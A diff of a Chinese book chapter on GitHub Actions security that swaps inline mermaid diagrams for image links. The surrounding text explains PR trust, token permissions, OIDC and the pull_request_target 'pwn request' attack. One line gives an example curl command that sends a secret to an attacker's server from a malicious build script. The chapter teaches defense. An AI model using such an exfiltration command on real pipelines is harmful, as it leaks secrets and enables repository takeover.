@@ -43,14 +43,7 @@ OIDC（OpenID Connect）是一种身份联合机制。它让 workflow 用一个�
 
 ### 10.1.5 概念关系图
 
-```mermaid
-flowchart TB
-    PR[Pull Request] --> Q{代码来源可信?}
-    Q -->|同仓分支<br/>提议者有写权限| TRUST[可信<br/>给 secrets + 写 token]
-    Q -->|外部 fork| UNTRUST[不可信<br/>只读 token + 无 secrets]
-    DEF[默认分支 workflow 定义] -.信任锚点.-> PERM[决定权限与 secret]
-    PRT[pull_request_target] -.读默认分支定义<br/>但若 checkout PR 代码则危险.-> DANGER[pwn request 风险]
-```
+![图 10-1](pic/ch10-security/fig-01.png)
 
 读图指引：整张图就一根判断轴——代码来源可不可信。同仓分支可信，给 secrets 和写权限；外部 fork 不可信，只读、无 secret。`pull_request_target` 是条特例通道：它读可信的默认分支定义、却给 fork 写权限，一旦有人在它里面 checkout 了 PR 代码，可信与不可信就混了，这就是右下角的 pwn request 风险（10.4 详解）。
 
@@ -80,15 +73,7 @@ GITHUB_TOKEN 在每个 job 启动时由平台铸造，job 结束失效。它对�
 - **整组替换，不是逐键合并**：一旦声明 permissions，未列出的权限全部变成 `none`。写一项 `contents: read`，其余权限（issues、pull-requests 等）一律归零。这点篇 5 的 5.7 已详述，是最小权限的强制手段。
 - **fork PR 强制只读**：公开 fork 的 PR，token 始终只读，permissions 写了 write 也无效。这是平台级硬规则。
 
-```mermaid
-flowchart TD
-    JOB[job 启动] --> MINT[平台铸造 GITHUB_TOKEN]
-    MINT --> SRC{PR 来自 fork?}
-    SRC -->|是| RO[强制只读<br/>permissions 写 write 也无效]
-    SRC -->|否| PERMK{有 permissions 声明?}
-    PERMK -->|有| REPLACE[整组替换：<br/>列出的按声明，未列出的 none]
-    PERMK -->|无| DEFAULT[用仓库/组织默认权限]
-```
+![图 10-2](pic/ch10-security/fig-02.png)
 
 ### 三、设计原因
 
@@ -112,14 +97,7 @@ token 一 job 一铸、用完即失效，是最小化泄露窗口——就算泄
 | 外部 fork（pull_request_target 事件）| 可写 | 能 | 危险——见 10.4，这是高危通道 |
 | Dependabot 发起的 PR | 按专门规则（默认受限）| 走 Dependabot secrets | 虽是本仓分支，但按不可信处理 |
 
-```mermaid
-flowchart TD
-    PR[PR 触发] --> SRC{来源}
-    SRC -->|同仓分支| SAME["token 可写 + 有 secrets<br/>（提议者本有写权限）"]
-    SRC -->|fork + pull_request| FORK["token 只读 + 无 secrets<br/>（最强保护）"]
-    SRC -->|fork + pull_request_target| PRT["token 可写 + 有 secrets<br/>高危，见 10.4"]
-    SRC -->|Dependabot| DEP["受限 + Dependabot 专用 secrets"]
-```
+![图 10-3](pic/ch10-security/fig-03.png)
 
 关键认知：**判据是"提议代码的人可不可信"，不是"是不是 PR"**。同仓分支 PR 的提议者已经有仓库写权限，再给他 secrets 不增加风险——他本来就能直接 push。fork PR 的提议者是陌生人，给只读无密是唯一安全的默认。
 
@@ -162,17 +140,7 @@ jobs:
 
 这就是 **pwn request**：攻击者开一个 fork PR，往代码里塞恶意逻辑（如在 build 脚本里加 `curl 攻击者服务器 -d $SECRET`），workflow 用 pull_request_target 拿着 secrets 和写 token 把这段代码跑了——secret 被外发，仓库被接管。
 
-```mermaid
-sequenceDiagram
-    participant ATK as 攻击者（fork PR）
-    participant GH as GitHub
-    participant WF as pull_request_target workflow
-    ATK->>GH: 开 fork PR，build 脚本里藏恶意代码
-    GH->>WF: 触发 pull_request_target（带 secrets + 写 token）
-    WF->>WF: checkout PR head（拉了恶意代码）
-    WF->>WF: npm build 执行了恶意代码
-    WF->>ATK: secret 被外发 / 仓库被改写
-```
+![图 10-4](pic/ch10-security/fig-04.png)
 
 防御：用 pull_request_target 时**绝不 checkout PR 代码**；需要构建不可信代码又要写权限，用"pull_request 无密构建 + workflow_run 接力带密处理"的两段式（详见篇 4）。
 
@@ -222,18 +190,7 @@ masking 的定位是"防手滑"，不是"防恶意"。它能挡住"不小心 ech
 
 ### 一、运行机制
 
-```mermaid
-sequenceDiagram
-    participant WF as workflow
-    participant GH as GitHub OIDC Provider
-    participant Cloud as 云厂商（AWS 等）
-    WF->>GH: 请求 OIDC 身份令牌（带 job 身份声明）
-    GH->>WF: 签发短期 JWT
-    WF->>Cloud: 用 JWT 换临时凭据
-    Cloud->>Cloud: 校验 JWT 来源（仓库/分支/环境）
-    Cloud->>WF: 颁发短期访问凭据
-    WF->>Cloud: 用临时凭据操作资源
-```
+![图 10-5](pic/ch10-security/fig-05.png)
 
 workflow 向 GitHub 要一个短期身份令牌，拿去云厂商换临时凭据。云端按令牌里的声明（哪个仓库、哪个分支、哪个 environment）做条件信任——只信任指定来源。需要 `permissions: id-token: write`。
 
